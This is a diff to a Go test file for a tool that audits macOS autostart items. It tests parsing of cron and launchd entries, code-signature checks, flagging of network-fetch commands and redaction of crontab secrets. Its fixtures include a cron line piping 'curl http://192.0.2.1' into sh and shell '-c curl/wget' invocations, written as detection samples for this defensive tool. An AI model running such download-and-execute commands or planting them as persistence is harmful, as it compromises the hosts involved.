@@ -1,6 +1,7 @@
 package collector
 
 import (
+	"encoding/json"
 	"os"
 	"path/filepath"
 	"regexp"
@@ -89,12 +90,107 @@ func TestLaunchItem(t *testing.T) {
 
 func TestParseCronAndDisabled(t *testing.T) {
 	c := parseCron("# x\nPATH=/bin\n*/5 * * * * /opt/a.sh\n@reboot /bin/bash /opt/b.sh\n0 1 * * * curl http://192.0.2.1 | sh\n1 2\n")
-	if len(c) != 3 || c[0].Program != "/opt/a.sh" || c[1].Script != "/opt/b.sh" || !reFetch.MatchString(c[2].inline) {
+	if len(c) != 3 || c[0].Program != "/opt/a.sh" || c[1].Script != "/opt/b.sh" || !reFetch.MatchString(c[2].inline) || !c[2].fetch {
 		t.Errorf("%+v", c)
 	}
 	d := parseDisabled("disabled services = {\n \"a.b\" => disabled\n \"c\" => enabled\n \"d\" => true\n}")
 	if len(d) != 3 || !d["a.b"] || d["c"] || !d["d"] {
 		t.Errorf("%v", d)
+	}
+}
+
+func TestConfirmSignature(t *testing.T) {
+	for _, c := range []struct {
+		ok, done bool
+		out      string
+		want     Signature
+	}{
+		{true, true, "", Signature{Kind: signApple, Team: "T", Notarized: true}},
+		{false, true, "test-requirement: code failed to satisfy specified code requirement(s)", Signature{Kind: signOther, Team: "T"}},
+		{false, true, "x: invalid signature (code or signature have been modified)", Signature{Kind: signOther, Broken: true}},
+		{false, true, "x: No such process", Signature{}},
+		{false, false, "", Signature{}},
+	} {
+		s := Signature{Kind: signApple, Team: "T", Notarized: true}
+		if s.confirm(c.ok, c.done, c.out); s != c.want {
+			t.Errorf("%q: %+v", c.out, s)
+		}
+	}
+	for out, kind := range map[string]string{
+		"/x/a=b/y: code object is not signed at all\n":                                    signNone,
+		"Authority=Software Signing\n/x: code object is not signed at all\n":              signNone,
+		"Executable=/x\nIdentifier=com.apple.x\nPlatform identifier=1\nIdentifier=evil\n": "",
+	} {
+		if s := parseCodesign(out); s.Kind != kind {
+			t.Errorf("%q: %+v", out, s)
+		}
+	}
+}
+
+func TestInterp(t *testing.T) {
+	for _, c := range []struct {
+		args, program, script string
+		inline, fetch         bool
+	}{
+		{"/bin/bash -e /opt/run.sh -c x", "/bin/bash", "/opt/run.sh", false, false},
+		{"/bin/bash -o pipefail -c curl", "/bin/bash", "", true, true},
+		{"/bin/bash --rcfile /etc/x -c true", "/bin/bash", "", true, false},
+		{"/usr/bin/python3 -W ignore -c exec", "/usr/bin/python3", "", true, false},
+		{"/usr/bin/python3 -m http.server", "/usr/bin/python3", "", true, false},
+		{"/usr/local/bin/node --require /a.js --eval=1", "/usr/local/bin/node", "", true, false},
+		{"/usr/bin/env -u A B=secret /bin/sh -c wget", "/bin/sh", "", true, true},
+		{"/usr/bin/nice -n 5 /opt/tool x", "/opt/tool", "", false, false},
+		{"/usr/bin/nohup /bin/sh /tmp/x.sh", "/bin/sh", "/tmp/x.sh", false, false},
+		{"/opt/unknown-wrapper sh -c curl", "/opt/unknown-wrapper", "", false, true},
+		{"/bin/sh /opt/curl-update.sh", "/bin/sh", "/opt/curl-update.sh", false, false},
+		{"/usr/bin/osascript /opt/a.scpt", "/usr/bin/osascript", "/opt/a.scpt", false, false},
+		{"/usr/local/bin/node --token hunter2", "/usr/local/bin/node", "", true, false},
+		{"/usr/bin/curl http://192.0.2.1", "/usr/bin/curl", "", false, true},
+		{"/bin/sh", "/bin/sh", "", false, false},
+		{"/usr/bin/env", "/usr/bin/env", "", false, false},
+	} {
+		args := strings.Fields(c.args)
+		it := AutostartItem{Program: args[0]}
+		it.finish(args, nil)
+		if it.Program != c.program || it.Script != c.script || (it.inline != "") != c.inline || it.fetch != c.fetch {
+			t.Errorf("%s: %q %q inline=%q fetch=%v", c.args, it.Program, it.Script, it.inline, it.fetch)
+		}
+	}
+}
+
+// Значения переменных из crontab не должны попасть на страницу и в уведомления.
+func TestCronHidesSecrets(t *testing.T) {
+	for _, cmd := range []string{"KEY=hunter2 /opt/a.sh", `KEY="a hunter2 b" /opt/a.sh`, `KEY=a\ hunter2 /opt/a.sh`, "env KEY=hunter2 /opt/a.sh",
+		"KEY=hunter2", "KEY=hunter2 /usr/bin/python3 /opt/a.py", "KEY=$(echo hunter2 x) /opt/a.sh", "/usr/bin/env KEY='x hunter2' /opt/a.sh",
+		"/usr/bin/env KEY='x /y/hunter2 z' /opt/a.sh", "/usr/local/bin/node --token '/y/hunter2 z'"} {
+		items := parseCron("0 1 * * * " + cmd)
+		if len(items) != 1 {
+			t.Fatalf("%s: %+v", cmd, items)
+		}
+		it := items[0]
+		b, _ := json.Marshal(it)
+		if strings.Contains(string(b)+it.target(), "hunter2") {
+			t.Errorf("%s: %s", cmd, b)
+		}
+	}
+	if it := parseCron("0 1 * * * KEY=hunter2 /opt/a.sh")[0]; it.Program != "/opt/a.sh" || it.Label != "cron: a.sh" {
+		t.Errorf("%+v", it)
+	}
+}
+
+func TestAutostartWatchSeesArguments(t *testing.T) {
+	item := func(args, env string) AutostartItem {
+		m, _ := parsePlist([]byte(plist("<key>ProgramArguments</key><array><string>/opt/a</string><string>" + args + "</string></array><key>EnvironmentVariables</key><dict><key>A</key><string>" + env + "</string></dict>")))
+		return launchItem("/d/f.plist", "agent", m)
+	}
+	var w autostartWatch
+	for i, c := range []struct {
+		args, env string
+		n         int
+	}{{"x", "1", 0}, {"x", "1", 0}, {"y", "1", 1}, {"y", "2", 1}} {
+		if ev := w.check(time.Now(), []AutostartItem{item(c.args, c.env)}); len(ev) != c.n {
+			t.Errorf("шаг %d: %+v", i, ev)
+		}
 	}
 }
 
